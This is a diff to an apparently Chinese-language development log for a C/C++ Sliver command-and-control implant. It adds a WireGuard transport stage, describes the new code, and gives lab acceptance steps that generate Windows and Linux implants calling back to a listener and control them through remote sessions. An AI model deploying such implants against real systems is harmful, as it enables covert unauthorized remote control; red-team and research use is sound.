@@ -3882,3 +3882,60 @@ wsl -d Ubuntu -- /bin/bash /mnt/d/GOPATH/src/C2/sliver/implant-cpp/tests/wgstub/
 - Step 2 WSL 实时 UDP：`run_wg_device_test.sh /tmp/wasm-c 45678` 5 行 `ok` + `wg device checks passed`，stub 日志同上（initiator index 2001829043）→ PASS。
 - Step 3 ctest：23 项 22 通过，唯一失败为旧的 `config_self_check`（与本条无关）；`wg_bootstrap` / `wg_noise` / `wg_device` 均 Passed → PASS。
 - 结论：**阶段 C-1 验收 PASS**。下一步 C-2（极简 IPv4/TCP 客户端栈 + key-exchange bootstrap + `MUX/1`/yamux/签名字帧 + `wg://` 上线）。
+
+---
+
+## 62. WireGuard 传输 阶段 C-2：IPv4/TCP 客户端 + key-exchange bootstrap + `wg://` 上线（2026-12-19，待验收）
+
+### 62.1 交付（子模块 `b331d64`）
+
+| 文件 | 内容 |
+|---|---|
+| `include/sliver/wg_tcp.h`、`src/transport/wg_tcp.c` | 极简 IPv4+TCP **客户端**：带 MSS 选项的 SYN → SYN-ACK → ACK；双向按序数据、累积 ACK、IPv4/TCP 校验和；64 KiB 接收缓冲；256 KiB 发送缓冲 + go-back-N 重传（300 ms）；乱序丢弃 + 重复 ACK；FIN/RST；`sliver_wg_parse_ipv4` |
+| `channel_mtls.c` + `channel.h` | 抽出共享的 `sliver_channel_stream_from_transport(transport, age key, server pubkey)`（接管 transport：写 `"MUX/1"` → yamux → 签名字帧 → `sliver_channel_t` STREAM）；mtls dial 变为 transport_connect + 该 helper（行为不变） |
+| `channel_wg.c` | 真实 `sliver_channel_wg_dial`：① 用构建期静态 WG keys 建设备并握手 → ② 隧道内 TCP `100.64.0.1:<keyExchangePort>` 读回 `"priv\|serverPub\|tunIP"`（`sliver_wg_parse_key_exchange`）→ ③ 用会话密钥重建并握手 → ④ 隧道内 TCP `100.64.0.1:<tcpCommsPort>` → 包成 `sliver_transport_t`（WireGuard / Noise_IK/ChaCha20-Poly1305）→ 共享 STREAM 通道。密钥来自 `SLIVER_SECRET_WG_*`，端口来自 `sliver_config_wg_key_exchange_port()` / `sliver_config_wg_tcp_comms_port()` |
+| CMake | `wg_tcp.c` 进核心库；`channel.h` 引 `transport.h`（共享 helper 原型） |
+
+验证（本轮已跑）：WSL gate-ON ctest **23 项 22 通过**（仅旧 `config_self_check`）；MinGW/MSVC gate ON/OFF 构建通过。**端到端上线（VM + 真实 server）尚未验收**，需按下面步骤实测。
+
+### 62.2 验收步骤（真机 `wg://` 上线）
+
+**准备**：server 用你当前重编的 `sliver-server-wga.exe`（含 cppbuild 的 WG 端口字段）；确认 Windows 主机 UDP 53（或你选的端口）对 VM 开放；VM 上能访问 `192.168.109.1`。
+
+**Step 1（server console）· 起 WireGuard listener**
+```text
+wg
+```
+（默认 `udp:53, tcp-comms:8888, key-exchange:1337`，与植入体默认一致；如 53 被占用：`wg -l 51820`，后面生成时 `--wg 192.168.109.1:51820`。）
+期望：`Starting Wireguard listener (udp:53, tcp-comms:8888, key-exchange:1337) ...` 与 `Successfully started job #N`。
+
+**Step 2（server console）· 生成只走 WG 的 C 植入体**
+```text
+generate-cpp --wg 192.168.109.1:53 --os windows --arch amd64 --format exe --toolchain mingw --save D:/GOPATH/src/C2/sliver/output/
+```
+期望：构建成功；在 `%USERPROFILE%\.sliver\slivers\windows\amd64\<NAME>\config.json` 里 `wg_implant_priv_key`、`wg_server_pub_key` 各 64 hex 字符、`wg_peer_tun_ip` 非空、`wg_key_exchange_port=1337`、`wg_tcp_comms_port=8888`（可用 `104 §59.2` Step 4 的 PowerShell 片段查）。
+（`generate-cpp` 的 `--wg` 已隐含 IncludeWG；不用再传 `--mtls`。若同一植入体同时配 mtls 也能测，但建议先用 WG-only 排除干扰。）
+
+**Step 3（Windows VM）· 运行植入体并看会话**
+- 运行 `D:/GOPATH/src/C2/sliver/output/<NAME>.exe`；
+- server console 输入 `sessions`，期望出现一行会话，**Transport 列为 `wg`**；
+- `use <SESSION_ID>` → `ping` → 期望 `Ping <n>` / `Pong <n>`；再 `whoami`、`ls` 正常。
+- 此时控制台的 `wg-portfwd` / `wg-socks` 等（阶段 D）才允许在 wg 会话上使用；普通命令可与 mtls 会话同样验收。
+
+**Step 4 · Linux（Kali）同样一遍**
+```text
+generate-cpp --wg 192.168.109.1:53 --os linux --arch amd64 --save D:/GOPATH/src/C2/sliver/output/
+```
+把生成的 `<NAME>` 运行在 Kali 上 → `sessions` 应出现 `Transport=wg` 的第二行（若同名/同 peer 冲突，先看 Step 1 listener 是否还在）→ `use` → `ping`/`whoami`。
+
+**排障提示**
+- 没出现会话：先看 server 控制台/日志里 `c2/wg` 的行（`Accepted connection to wg key exchange listener` 等）与 Windows 主机防火墙是否放行 UDP 53；再确认 `wg` listener job 仍在（`jobs`）。
+- 若卡在 key exchange/握手：宿主 `wgstub` 类测试可先复跑验证 C 侧设备（`104 §61`）。
+- 生成出来的 config.json 若 WG 字段为空：检查 `--wg` 是否真的进了 C2 列表（generate-cpp 的 `--wg` 是 `host:port` 或 `wg://host:port`）。
+
+### 62.3 判据
+
+- Step 1 `wg` listener 启动成功；
+- Step 2 生成的 config.json 有完整 WG 字段（64 hex ×2 + tun IP + 1337/8888）；
+- Step 3 Windows 与 Step 4 Linux 均出现 **Transport=wg** 的会话，`ping` 返回 `Pong`，`whoami`/`ls` 正常；
+- 回归：既有 mtls 流程不受影响（`104 §57` 等此前 PASS 项）。
